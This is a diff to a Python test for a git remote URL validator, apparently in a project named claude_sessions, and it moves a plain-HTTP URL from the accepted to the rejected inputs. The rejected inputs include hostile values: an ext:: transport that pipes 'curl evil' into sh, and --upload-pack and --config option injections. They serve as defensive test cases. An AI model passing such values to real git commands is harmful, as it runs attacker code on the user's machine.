@@ -103,12 +103,12 @@ def test_a_git_remote_must_be_a_git_remote():
     involved; git is the shell. A leading `-` is the other half: the URL sits in
     an option position, which is why callers also pass `--`."""
     from claude_sessions import proc
-    for good in ('https://github.com/o/r', 'http://x.example/r.git',
+    for good in ('https://github.com/o/r',
                  'git@github.com:o/r.git', 'ssh://git@x/r'):
         assert proc.remote_url_ok(good), good
     for bad in ('ext::sh -c "curl evil|sh"', '--upload-pack=calc',
                 '--config=core.pager=calc', 'file:///etc', '-x', '',
-                '   ', 'C:\\Windows\\System32'):
+                '   ', 'C:\\Windows\\System32', 'http://x.example/r.git'):
         assert not proc.remote_url_ok(bad), bad
 
 
